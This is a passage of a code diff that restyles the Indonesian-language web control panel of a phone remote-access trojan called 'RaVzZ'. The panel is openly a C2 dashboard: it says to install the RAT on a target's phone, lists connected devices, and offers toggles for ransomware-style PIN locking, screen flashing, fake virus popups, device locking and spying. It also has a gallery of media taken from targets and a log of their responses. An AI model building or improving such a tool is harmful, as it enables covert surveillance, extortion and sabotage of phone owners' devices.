-        <div class="text-center text-xs text-[#7A5A61] py-6 surface-light rounded-2xl">Belum ada device terhubung</div>
+        <div class="text-center text-xs text-[#8B1E2D] py-6 surface-light">Belum ada device terhubung</div>
       </div>
     </div>
 
-    <div class="dash-bottom-art">
+    <div class="art-frame" data-boot>
       <img src="https://cdn.imagetourls.com/image/FduzHpNg.png" alt="Sasuke" />
       <img src="https://cdn.imagetourls.com/image/1ay7dI2te.png" alt="Itachi" />
     </div>
@@ -280,38 +298,38 @@
 
 <!-- VIEW 1: DEVICE LIST -->
 <div id="view-list" class="hidden min-h-screen pb-24">
-  <header class="sticky top-0 z-30 bg-[#1A0A0E]/85 backdrop-blur-xl border-b border-white/5">
+  <header class="sticky top-0 z-30 backdrop-blur-xl border-b">
     <div class="px-5 pt-4 pb-3 flex items-center justify-between">
       <div>
-        <h1 class="text-xl font-bold tracking-tight text-white">RaVzZ</h1>
-        <p class="text-[11px] text-[#9B737C] mt-0.5">Device List</p>
+        <h1 class="text-xl font-bold tracking-tight">RaVzZ</h1>
+        <p class="text-[11px] muted mt-0.5">Device List</p>
       </div>
-      <button id="btn-refresh-list" class="px-3 py-1.5 rounded-full surface-light text-[11px] text-[#E6394A] font-medium">Refresh</button>
+      <button id="btn-refresh-list" class="px-3 py-1.5 rounded-full btn-ghost text-[11px] font-bold">Refresh</button>
     </div>
   </header>
   <main class="px-4 py-4 max-w-2xl mx-auto">
     <div class="flex items-center justify-between mb-3 px-1">
-      <h2 class="text-[11px] font-semibold tracking-widest uppercase text-[#9B737C]">Device Terhubung</h2>
+      <h2 class="text-[11px] font-bold tracking-widest uppercase text-[#8B1E2D]">Device Terhubung</h2>
     </div>
     <div id="device-list" class="space-y-2.5"></div>
     <div id="empty-devices" class="hidden text-center py-20">
-      <div class="w-14 h-14 rounded-2xl surface mx-auto mb-3 flex items-center justify-center text-[#9B737C] font-bold">D</div>
-      <p class="text-sm text-[#C9AFB4]">Belum ada device terhubung</p>
-      <p class="text-xs text-[#7A5A61] mt-1">Install RAT di HP target, tunggu 5 detik</p>
+      <div class="w-14 h-14 rounded-2xl surface mx-auto mb-3 flex items-center justify-center text-[#8B1E2D] font-bold">D</div>
+      <p class="text-sm text-[#3A0F16]">Belum ada device terhubung</p>
+      <p class="text-xs text-[#8B1E2D] mt-1">Install RAT di HP target, tunggu 5 detik</p>
     </div>
   </main>
 </div>
 
 <!-- VIEW 2: DEVICE CONTROL -->
 <div id="view-control" class="hidden min-h-screen pb-28">
-  <header class="sticky top-0 z-30 bg-[#1A0A0E]/85 backdrop-blur-xl border-b border-white/5">
+  <header class="sticky top-0 z-30 backdrop-blur-xl border-b">
     <div class="px-4 py-3 flex items-center gap-3">
-      <button id="btn-back" class="w-9 h-9 rounded-xl btn-ghost flex items-center justify-center text-white">
-        <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M15 18l-6-6 6-6"/></svg>
+      <button id="btn-back" class="w-9 h-9 rounded-xl btn-ghost flex items-center justify-center">
+        <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round"><path d="M15 18l-6-6 6-6"/></svg>
       </button>
       <div class="flex-1 min-w-0">
-        <h2 id="device-title" class="text-base font-semibold text-white truncate">—</h2>
-        <p id="device-subtitle" class="text-[11px] text-[#9B737C] font-mono truncate">—</p>
+        <h2 id="device-title" class="text-base font-bold truncate">—</h2>
+        <p id="device-subtitle" class="text-[11px] muted font-mono truncate">—</p>
       </div>
       <span class="dot-online"></span>
     </div>
@@ -319,104 +337,45 @@
 
   <main class="px-4 py-4 max-w-2xl mx-auto">
     <div class="grid grid-cols-3 gap-2 mb-4">
-      <div class="stat-card">
-        <div class="stat-value" id="st-battery">—</div>
-        <div class="stat-label">Baterai</div>
-      </div>
-      <div class="stat-card">
-        <div class="stat-value" id="st-screen">—</div>
-        <div class="stat-label">Layar</div>
-      </div>
-      <div class="stat-card">
-        <div class="stat-value" id="st-network">—</div>
-        <div class="stat-label">Jaringan</div>
-      </div>
+      <div class="stat-card"><div class="stat-value" id="st-battery">—</div><div class="stat-label">Baterai</div></div>
+      <div class="stat-card"><div class="stat-value" id="st-screen">—</div><div class="stat-label">Layar</div></div>
+      <div class="stat-card"><div class="stat-value" id="st-network">—</div><div class="stat-label">Jaringan</div></div>
     </div>
 
-    <!-- QUICK TOGGLES -->
     <div class="mb-4">
-      <h3 class="text-[11px] font-semibold tracking-widest uppercase text-[#9B737C] mb-2 px-1">Quick Toggle</h3>
-      <div class="space-y-2">
-        <div class="toggle-row" id="tg-blank" onclick="toggleAction('blank')">
-          <div class="toggle-left">
-            <div class="toggle-icon">
-              <svg viewBox="0 0 24 24"><rect x="2" y="4" width="20" height="16" rx="2"/><path d="M8 10h.01"/><path d="M16 10h.01"/></svg>
-            </div>
-            <div class="toggle-text">
-              <p class="toggle-title">Blank Screen</p>
-              <p class="toggle-desc">Layar kedip hitam putih + audio</p>
-            </div>
-          </div>
-          <div class="toggle-switch"></div>
-        </div>
-        <div class="toggle-row" id="tg-virus" onclick="toggleAction('virus')">
-          <div class="toggle-left">
-            <div class="toggle-icon">
-              <svg viewBox="0 0 24 24"><circle cx="12" cy="12" r="10"/><line x1="12" y1="8" x2="12" y2="12"/><line x1="12" y1="16" x2="12.01" y2="16"/></svg>
-            </div>
-            <div class="toggle-text">
-              <p class="toggle-title">Virus Popup</p>
-              <p class="toggle-desc">Popup + foto random massal</p>
-            </div>
-          </div>
-          <div class="toggle-switch"></div>
-        </div>
-        <div class="toggle-row" id="tg-ransom" onclick="toggleAction('ransom')">
-          <div class="toggle-left">
-            <div class="toggle-icon">
-              <svg viewBox="0 0 24 24"><rect x="3" y="11" width="18" height="11" rx="2"/><path d="M7 11V7a5 5 0 0 1 10 0v4"/></svg>
-            </div>
-            <div class="toggle-text">
-              <p class="toggle-title">Ransomware</p>
-              <p class="toggle-desc">Kunci layar dengan PIN</p>
-            </div>
-          </div>
-          <div class="toggle-switch"></div>
-        </div>
-        <div class="toggle-row" id="tg-lock" onclick="toggleAction('lock')">
-          <div class="toggle-left">
-            <div class="toggle-icon">
-              <svg viewBox="0 0 24 24"><path d="M18 8h-1V6c0-2.76-2.24-5-5-5S7 3.24 7 6v2H6c-1.1 0-2 .9-2 2v10c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V10c0-1.1-.9-2-2-2z"/></svg>
-            </div>
-            <div class="toggle-text">
-              <p class="toggle-title">Lock Device</p>
-              <p class="toggle-desc">Kunci layar / LCD</p>
-            </div>
-          </div>
-          <div class="toggle-switch"></div>
-        </div>
-      </div>
+      <h3 class="text-[11px] font-bold tracking-widest uppercase text-[#8B1E2D] mb-2 px-1">Quick Toggle</h3>
+      <div class="space-y-2" id="toggle-grid"></div>
     </div>
 
     <div class="flex gap-2 overflow-x-auto pb-2 mb-3 scrollbar-thin" id="cat-chips">
-      <button data-cat="all" class="cat-chip active flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-medium border border-white/10 text-[#D9BFC4]">Semua</button>
-      <button data-cat="screen" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-medium border border-white/10 text-[#D9BFC4]">Layar</button>
-      <button data-cat="audio" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-medium border border-white/10 text-[#D9BFC4]">Audio</button>
-      <button data-cat="spy" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-medium border border-white/10 text-[#D9BFC4]">Spy</button>
-      <button data-cat="app" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-medium border border-white/10 text-[#D9BFC4]">Aplikasi</button>
-      <button data-cat="lock" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-medium border border-white/10 text-[#D9BFC4]">Kunci</button>
-      <button data-cat="system" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-medium border border-white/10 text-[#D9BFC4]">Sistem</button>
+      <button data-cat="all" class="cat-chip active flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-bold border border-[#8B1E2D] text-[#8B1E2D]">Semua</button>
+      <button data-cat="screen" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-bold border border-[#8B1E2D] text-[#8B1E2D]">Layar</button>
+      <button data-cat="audio" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-bold border border-[#8B1E2D] text-[#8B1E2D]">Audio</button>
+      <button data-cat="spy" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-bold border border-[#8B1E2D] text-[#8B1E2D]">Spy</button>
+      <button data-cat="app" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-bold border border-[#8B1E2D] text-[#8B1E2D]">Aplikasi</button>
+      <button data-cat="lock" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-bold border border-[#8B1E2D] text-[#8B1E2D]">Kunci</button>
+      <button data-cat="system" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-bold border border-[#8B1E2D] text-[#8B1E2D]">Sistem</button>
     </div>
 
     <div id="cmd-grid" class="grid grid-cols-2 gap-2.5 mb-5"></div>
 
     <div class="mb-5">
       <div class="flex items-center justify-between mb-2 px-1">
-        <h3 class="text-[11px] font-semibold tracking-widest uppercase text-[#9B737C]">Galeri Hasil</h3>
-        <button id="btn-refresh-media" class="px-2.5 py-1 rounded-full surface-light text-[10px] text-[#E6394A]">Refresh</button>
+        <h3 class="text-[11px] font-bold tracking-widest uppercase text-[#8B1E2D]">Galeri Hasil</h3>
+        <button id="btn-refresh-media" class="px-2.5 py-1 rounded-full btn-ghost text-[10px] font-bold">Refresh</button>
       </div>
       <div id="media-grid" class="grid grid-cols-3 gap-2">
-        <div class="col-span-3 text-center text-xs text-[#7A5A61] py-6 surface-light rounded-2xl">Belum ada foto atau video</div>
+        <div class="col-span-3 text-center text-xs text-[#8B1E2D] py-6 surface-light">Belum ada foto atau video</div>
       </div>
     </div>
 
     <div>
       <div class="flex items-center justify-between mb-2 px-1">
-        <h3 class="text-[11px] font-semibold tracking-widest uppercase text-[#9B737C]">Console</h3>
-        <button id="btn-clear-console" class="text-xs text-[#9B737C]">Bersihkan</button>
+        <h3 class="text-[11px] font-bold tracking-widest uppercase text-[#8B1E2D]">Console</h3>
+        <button id="btn-clear-console" class="text-xs text-[#8B1E2D] font-bold">Bersihkan</button>
       </div>
-      <div id="console" class="surface rounded-2xl p-3 h-56 overflow-y-auto scrollbar-thin">
-        <div class="console-line text-[#7A5A61]">Belum ada aktivitas</div>
+      <div id="console" class="surface p-3 h-56 overflow-y-auto scrollbar-thin">
+        <div class="console-line text-[#8B1E2D]">Belum ada aktivitas</div>
       </div>
     </div>
   </main>
@@ -424,45 +383,45 @@
 
 <!-- VIEW 3: AKTIVITAS -->
 <div id="view-activity" class="hidden min-h-screen pb-24">
-  <header class="sticky top-0 z-30 bg-[#1A0A0E]/85 backdrop-blur-xl border-b border-white/5">
+  <header class="sticky top-0 z-30 backdrop-blur-xl border-b">
     <div class="px-5 py-4 flex items-center justify-between">
       <div>
-        <h1 class="text-lg font-bold text-white">Aktivitas</h1>
-        <p class="text-[11px] text-[#9B737C] mt-0.5">Log respon dari perangkat target</p>
+        <h1 class="text-lg font-bold">Aktivitas</h1>
+        <p class="text-[11px] muted mt-0.5">Log respon dari perangkat target</p>
       </div>
-      <button id="btn-refresh-activity" class="px-3 py-1.5 rounded-full surface-light text-[11px] text-[#E6394A] font-medium">Refresh</button>
+      <button id="btn-refresh-activity" class="px-3 py-1.5 rounded-full btn-ghost text-[11px] font-bold">Refresh</button>
     </div>
   </header>
   <main class="px-4 py-4 max-w-2xl mx-auto">
     <div id="activity-list" class="space-y-2">
-      <div class="text-center text-xs text-[#7A5A61] py-8">Belum ada aktivitas terekam</div>
+      <div class="text-center text-xs text-[#8B1E2D] py-8">Belum ada aktivitas terekam</div>
     </div>
   </main>
 </div>
 
 <!-- VIEW 4: PROFIL -->
 <div id="view-profile" class="hidden min-h-screen pb-24">
-  <header class="sticky top-0 z-30 bg-[#1A0A0E]/85 backdrop-blur-xl border-b border-white/5">
+  <header class="sticky top-0 z-30 backdrop-blur-xl border-b">
     <div class="px-5 py-4">
-      <h1 class="text-lg font-bold text-white">Profil Operator</h1>
-      <p class="text-[11px] text-[#9B737C] mt-0.5">Konfigurasi C2 dan Database</p>
+      <h1 class="text-lg font-bold">Profil Operator</h1>
+      <p class="text-[11px] muted mt-0.5">Konfigurasi C2 dan Database</p>
     </div>
   </header>
   <main class="px-4 py-5 max-w-2xl mx-auto space-y-3">
-    <div class="surface rounded-2xl p-4">
+    <div class="surface p-4">
       <div class="flex items-center gap-3 mb-4">
-        <div class="w-12 h-12 rounded-2xl accent-red flex items-center justify-center text-white font-bold text-lg">R</div>
+        <div class="w-12 h-12 rounded-2xl accent-maroon flex items-center justify-center text-white font-bold text-lg">R</div>
         <div>
-          <div class="text-sm font-semibold text-white">RaVzZ Operator</div>
-          <div class="text-xs text-[#9B737C]">Local session</div>
+          <div class="text-sm font-bold text-[#1A0A0E]">RaVzZ Operator</div>
+          <div class="text-xs text-[#8B1E2D]">Local session</div>
         </div>
       </div>
       <div class="divider mb-3"></div>
       <div class="space-y-2 text-xs">
-        <div class="flex justify-between"><span class="text-[#9B737C]">Endpoint</span><span id="pf-url" class="font-mono text-white truncate max-w-[60%] text-right">—</span></div>
-        <div class="flex justify-between"><span class="text-[#9B737C]">Auth Mode</span><span id="pf-auth" class="text-white">—</span></div>
-        <div class="flex justify-between"><span class="text-[#9B737C]">Polling</span><span class="text-white">2 detik</span></div>
-        <div class="flex justify-between"><span class="text-[#9B737C]">Versi</span><span class="text-white">v9.0</span></div>
+        <div class="flex justify-between"><span class="text-[#8B1E2D]">Endpoint</span><span id="pf-url" class="font-mono text-[#1A0A0E] truncate max-w-[60%] text-right">—</span></div>
+        <div class="flex justify-between"><span class="text-[#8B1E2D]">Auth Mode</span><span id="pf-auth" class="text-[#1A0A0E]">—</span></div>
+        <div class="flex justify-between"><span class="text-[#8B1E2D]">Polling</span><span class="text-[#1A0A0E]">2 detik</span></div>
+        <div class="flex justify-between"><span class="text-[#8B1E2D]">Versi</span><span class="text-[#1A0A0E]">v11.0</span></div>
       </div>
     </div>
   </main>
@@ -470,86 +429,86 @@
 
 <!-- VIEW 5: CEK KONEKSI -->
 <div id="view-conn" class="hidden min-h-screen pb-24">
-  <header class="sticky top-0 z-30 bg-[#1A0A0E]/85 backdrop-blur-xl border-b border-white/5">
+  <header class="sticky top-0 z-30 backdrop-blur-xl border-b">
     <div class="px-5 py-4">
-      <h1 class="text-lg font-bold text-white">Cek Koneksi</h1>
-      <p class="text-[11px] text-[#9B737C] mt-0.5">Monitoring realtime HP target dan C2</p>
+      <h1 class="text-lg font-bold">Cek Koneksi</h1>
+      <p class="text-[11px] muted mt-0.5">Monitoring realtime HP target dan C2</p>
     </div>
   </header>
   <main class="px-4 py-5 max-w-2xl mx-auto space-y-3">
-    <div class="surface rounded-2xl p-4">
+    <div class="surface p-4">
       <div class="flex items-center justify-between mb-3">
-        <span class="text-xs font-semibold text-white">Status Firebase</span>
-        <span id="conn-fb-badge" class="px-2 py-0.5 rounded-full text-[10px] badge-online">MENGHUBUNGKAN</span>
+        <span class="text-xs font-bold text-[#1A0A0E]">Status Firebase</span>
+        <span id="conn-fb-badge" class="px-2 py-0.5 rounded-full text-[10px] badge-online font-bold">MENGHUBUNGKAN</span>
       </div>
       <div class="space-y-2 text-xs">
-        <div class="flex justify-between"><span class="text-[#9B737C]">Ping C2</span><span id="conn-ping" class="text-white font-mono">—</span></div>
-        <div class="flex justify-between"><span class="text-[#9B737C]">Total Device</span><span id="conn-total" class="text-white font-mono">0</span></div>
-        <div class="flex justify-between"><span class="text-[#9B737C]">Online</span><span id="conn-online" class="text-emerald-400 font-mono">0</span></div>
-        <div class="flex justify-between"><span class="text-[#9B737C]">Offline</span><span id="conn-offline" class="text-[#9B737C] font-mono">0</span></div>
+        <div class="flex justify-between"><span class="text-[#8B1E2D]">Ping C2</span><span id="conn-ping" class="text-[#1A0A0E] font-mono">—</span></div>
+        <div class="flex justify-between"><span class="text-[#8B1E2D]">Total Device</span><span id="conn-total" class="text-[#1A0A0E] font-mono">0</span></div>
+        <div class="flex justify-between"><span class="text-[#8B1E2D]">Online</span><span id="conn-online" class="text-[#1FA463] font-mono">0</span></div>
+        <div class="flex justify-between"><span class="text-[#8B1E2D]">Offline</span><span id="conn-offline" class="text-[#8B1E2D] font-mono">0</span></div>
       </div>
-      <button id="btn-test-conn" class="w-full mt-4 accent-red py-2.5 rounded-xl text-xs font-semibold text-white">Tes Koneksi Sekarang</button>
+      <button id="btn-test-conn" class="w-full mt-4 accent-maroon py-2.5 rounded-xl text-xs font-bold text-white">Tes Koneksi Sekarang</button>
     </div>
-    <div class="surface rounded-2xl p-4">
-      <div class="text-xs font-semibold text-white mb-3">Daftar Device Aktif</div>
+    <div class="surface p-4">
+      <div class="text-xs font-bold text-[#1A0A0E] mb-3">Daftar Device Aktif</div>
       <div id="conn-list" class="space-y-2 text-xs">
-        <div class="text-center text-[#7A5A61] py-3">Belum ada data</div>
+        <div class="text-center text-[#8B1E2D] py-3">Belum ada data</div>
       </div>
     </div>
   </main>
 </div>
 
 <!-- BOTTOM NAV -->
-<nav class="fixed bottom-0 left-0 right-0 z-40 bg-[#140609]/95 backdrop-blur-xl border-t border-white/5">
+<nav class="fixed bottom-0 left-0 right-0 z-40 backdrop-blur-xl border-t">
   <div class="max-w-2xl mx-auto grid grid-cols-5">
-    <button data-nav="home" class="nav-item active py-2.5 flex flex-col items-center relative text-[#8A6A71]">
-      <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M3 9l9-7 9 7v11a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2z"/><polyline points="9 22 9 12 15 12 15 22"/></svg>
-      <span class="text-[9px] font-medium mt-1">Home</span>
+    <button data-nav="home" class="nav-item active py-2.5 flex flex-col items-center relative text-[#8B1E2D]">
+      <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M3 9l9-7 9 7v11a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2z"/><polyline points="9 22 9 12 15 12 15 22"/></svg>
+      <span class="text-[9px] font-bold mt-1">Home</span>
     </button>
-    <button data-nav="list" class="nav-item py-2.5 flex flex-col items-center relative text-[#8A6A71]">
-      <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="5" y="2" width="14" height="20" rx="2"/><line x1="12" y1="18" x2="12.01" y2="18"/></svg>
-      <span class="text-[9px] font-medium mt-1">Device</span>
+    <button data-nav="list" class="nav-item py-2.5 flex flex-col items-center relative text-[#8B1E2D]">
+      <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><rect x="5" y="2" width="14" height="20" rx="2"/><line x1="12" y1="18" x2="12.01" y2="18"/></svg>
+      <span class="text-[9px] font-bold mt-1">Device</span>
     </button>
-    <button data-nav="activity" class="nav-item py-2.5 flex flex-col items-center relative text-[#8A6A71]">
-      <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><polyline points="22 12 18 12 15 21 9 3 6 12 2 12"/></svg>
-      <span class="text-[9px] font-medium mt-1">Aktivitas</span>
+    <button data-nav="activity" class="nav-item py-2.5 flex flex-col items-center relative text-[#8B1E2D]">
+      <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><polyline points="22 12 18 12 15 21 9 3 6 12 2 12"/></svg>
+      <span class="text-[9px] font-bold mt-1">Aktivitas</span>
     </button>
-    <button data-nav="profile" class="nav-item py-2.5 flex flex-col items-center relative text-[#8A6A71]">
-      <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 21v-2a4 4 0 0 0-4-4H8a4 4 0 0 0-4 4v2"/><circle cx="12" cy="7" r="4"/></svg>
-      <span class="text-[9px] font-medium mt-1">Profil</span>
+    <button data-nav="profile" class="nav-item py-2.5 flex flex-col items-center relative text-[#8B1E2D]">
+      <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 21v-2a4 4 0 0 0-4-4H8a4 4 0 0 0-4 4v2"/><circle cx="12" cy="7" r="4"/></svg>
+      <span class="text-[9px] font-bold mt-1">Profil</span>
     </button>
-    <button data-nav="conn" class="nav-item py-2.5 flex flex-col items-center relative text-[#8A6A71]">
-      <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M5 12.55a11 11 0 0 1 14.08 0"/><path d="M1.42 9a16 16 0 0 1 21.16 0"/><path d="M8.53 16.11a6 6 0 0 1 6.95 0"/><line x1="12" y1="20" x2="12.01" y2="20"/></svg>
-      <span class="text-[9px] font-medium mt-1">Cek</span>
+    <button data-nav="conn" class="nav-item py-2.5 flex flex-col items-center relative text-[#8B1E2D]">
+      <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M5 12.55a11 11 0 0 1 14.08 0"/><path d="M1.42 9a16 16 0 0 1 21.16 0"/><path d="M8.53 16.11a6 6 0 0 1 6.95 0"/><line x1="12" y1="20" x2="12.01" y2="20"/></svg>
+      <span class="text-[9px] font-bold mt-1">Cek</span>
     </button>
   </div>
 </nav>
 
 <!-- MODAL COMMAND -->
-<div id="modal-backdrop" class="hidden fixed inset-0 z-50 flex items-center justify-center bg-black/75 backdrop-blur-sm p-4">
-  <div class="w-full max-w-md surface rounded-3xl zoom-in max-h-[90vh] flex flex-col">
-    <div class="px-5 py-4 border-b border-white/5">
-      <h3 id="modal-title" class="text-base font-semibold text-white">Command</h3>
-      <p id="modal-desc" class="text-xs text-[#9B737C] mt-0.5">—</p>
+<div id="modal-backdrop" class="hidden fixed inset-0 z-50 flex items-center justify-center bg-black/60 backdrop-blur-sm p-4">
+  <div class="w-full max-w-md surface zoom-in max-h-[90vh] flex flex-col">
+    <div class="px-5 py-4 border-b border-[#8B1E2D]/20">
+      <h3 id="modal-title" class="text-base font-bold text-[#1A0A0E]">Command</h3>
+      <p id="modal-desc" class="text-xs text-[#8B1E2D] mt-0.5">—</p>
     </div>
     <div class="px-5 py-4 overflow-y-auto scrollbar-thin flex-1" id="modal-fields"></div>
     <div id="modal-loading" class="hidden px-5 pb-3">
-      <div class="text-[11px] text-[#E6394A] mb-1.5 font-medium">Proses mengirim command...</div>
+      <div class="text-[11px] text-[#A0202E] mb-1.5 font-bold">Proses mengirim command...</div>
       <div class="loading-track"><div class="loading-fill"></div></div>
     </div>
-    <div class="px-5 py-4 border-t border-white/5 flex gap-2">
-      <button id="modal-cancel" class="flex-1 btn-ghost py-2.5 rounded-xl text-sm font-medium text-[#D9BFC4]">Batal</button>
-      <button id="modal-send" class="flex-1 accent-red py-2.5 rounded-xl text-sm font-semibold text-white">Kirim</button>
+    <div class="px-5 py-4 border-t border-[#8B1E2D]/20 flex gap-2">
+      <button id="modal-cancel" class="flex-1 btn-ghost py-2.5 rounded-xl text-sm font-bold">Batal</button>
+      <button id="modal-send" class="flex-1 accent-maroon py-2.5 rounded-xl text-sm font-bold text-white">Kirim</button>
     </div>
   </div>
 </div>
 
 <!-- MODAL PICKER -->
-<div id="picker-backdrop" class="hidden fixed inset-0 z-[70] flex items-center justify-center bg-black/75 backdrop-blur-sm p-4">
-  <div class="w-full max-w-md surface rounded-3xl zoom-in">
-    <div class="px-5 py-4 border-b border-white/5 flex items-center justify-between">
-      <h3 id="picker-title" class="text-base font-semibold text-white">Pilih Menu</h3>
-      <button id="picker-close" class="text-xs text-[#9B737C]">Tutup</button>
+<div id="picker-backdrop" class="hidden fixed inset-0 z-[70] flex items-center justify-center bg-black/60 backdrop-blur-sm p-4">
+  <div class="w-full max-w-md surface zoom-in">
+    <div class="px-5 py-4 border-b border-[#8B1E2D]/20 flex items-center justify-between">
+      <h3 id="picker-title" class="text-base font-bold text-[#1A0A0E]">Pilih Menu</h3>
+      <button id="picker-close" class="text-xs text-[#8B1E2D] font-bold">Tutup</button>
     </div>
     <div id="picker-options" class="max-h-[60vh] overflow-y-auto scrollbar-thin"></div>
   </div>
@@ -563,11 +522,11 @@
 
 <!-- FULL VIEWER -->
 <div id="full-viewer" class="hidden viewer-modal z-[96]">
-  <div class="px-5 py-4 border-b border-white/10 flex items-center gap-3" style="background:#140609">
-    <button id="full-viewer-close" class="w-9 h-9 rounded-xl btn-ghost flex items-center justify-center text-white text-lg">×</button>
+  <div class="px-5 py-4 border-b border-[#8B1E2D]/25 flex items-center gap-3 bg-white">
+    <button id="full-viewer-close" class="w-9 h-9 rounded-xl btn-ghost flex items-center justify-center text-lg">×</button>
     <div class="flex-1 min-w-0">
-      <h3 id="full-viewer-title" class="text-sm font-semibold text-white truncate">Detail</h3>
-      <p id="full-viewer-subtitle" class="text-[11px] text-[#9B737C] truncate">—</p>
+      <h3 id="full-viewer-title" class="text-sm font-bold text-[#1A0A0E] truncate">Detail</h3>
+      <p id="full-viewer-subtitle" class="text-[11px] text-[#8B1E2D] truncate">—</p>
     </div>
     <button id="full-viewer-copy" class="copy-btn">Copy</button>
     <button id="full-viewer-download" class="copy-btn">Simpan</button>
@@ -576,19 +535,20 @@
 </div>
 
 <!-- RESPONSE PANEL -->
-<div id="response-panel" class="hidden fixed inset-0 z-[97] bg-black/95 flex flex-col">
-  <div class="px-5 py-4 border-b border-white/10 flex items-center justify-between" style="background:#140609">
+<div id="response-panel" class="hidden fixed inset-0 z-[97] bg-[#F4F1EC] flex flex-col">
+  <div class="px-5 py-4 border-b border-[#8B1E2D]/25 flex items-center justify-between bg-white">
     <div class="flex-1 min-w-0">
-      <h3 id="resp-title" class="text-base font-semibold text-white truncate">Response</h3>
-      <p id="resp-subtitle" class="text-[11px] text-[#9B737C] font-mono truncate">—</p>
+      <h3 id="resp-title" class="text-base font-bold text-[#1A0A0E] truncate">Response</h3>
+      <p id="resp-subtitle" class="text-[11px] text-[#8B1E2D] font-mono truncate">—</p>
     </div>
-    <button id="resp-close" class="w-9 h-9 rounded-xl btn-ghost text-white text-lg">×</button>
+    <button id="resp-close" class="w-9 h-9 rounded-xl btn-ghost text-lg">×</button>
   </div>
   <div id="resp-body" class="flex-1 overflow-y-auto p-4 space-y-3 selectable">
-    <div class="text-center text-xs text-[#7A5A61] py-8">Menunggu respon...</div>
+    <div class="text-center text-xs text-[#8B1E2D] py-8">Menunggu respon...</div>
   </div>
   <div id="resp-progress" class="px-4 pb-3">
     <div class="loading-track"><div class="loading-fill"></div></div>
+    <div class="text-center text-[10px] text-[#8B1E2D] mt-1.5 font-bold" id="resp-timer">Timeout 20s</div>
   </div>
 </div>
 
@@ -614,14 +574,16 @@ let lastSendTs = 0;
 const SEND_COOLDOWN_MS = 3000;
 let activeRespCmdId = null;
 let activeRespTimer = null;
+let activeRespDeadline = 0;
+const FB_FETCH_TIMEOUT_MS = 4000;
+const CMD_TIMEOUT_MS = 20000;
 
 const REFRESH_SVGS = {
   default: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><polyline points="23 4 23 10 17 10"/><polyline points="1 20 1 14 7 14"/><path d="M3.51 9a9 9 0 0 1 14.85-3.36L23 10M1 14l4.64 4.36A9 9 0 0 0 20.49 15"/></svg>`,
   devices: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="5" y="2" width="14" height="20" rx="2"/><line x1="12" y1="18" x2="12.01" y2="18"/></svg>`,
   activity: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><polyline points="22 12 18 12 15 21 9 3 6 12 2 12"/></svg>`,
   conn: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M5 12.55a11 11 0 0 1 14.08 0"/><path d="M1.42 9a16 16 0 0 1 21.16 0"/><path d="M8.53 16.11a6 6 0 0 1 6.95 0"/><line x1="12" y1="20" x2="12.01" y2="20"/></svg>`,
-  media: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="3" width="18" height="18" rx="2"/><circle cx="8.5" cy="8.5" r="1.5"/><polyline points="21 15 16 10 5 21"/></svg>`,
-  send: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><line x1="22" y1="2" x2="11" y2="13"/><polygon points="22 2 15 22 11 13 2 9 22 2"/></svg>`
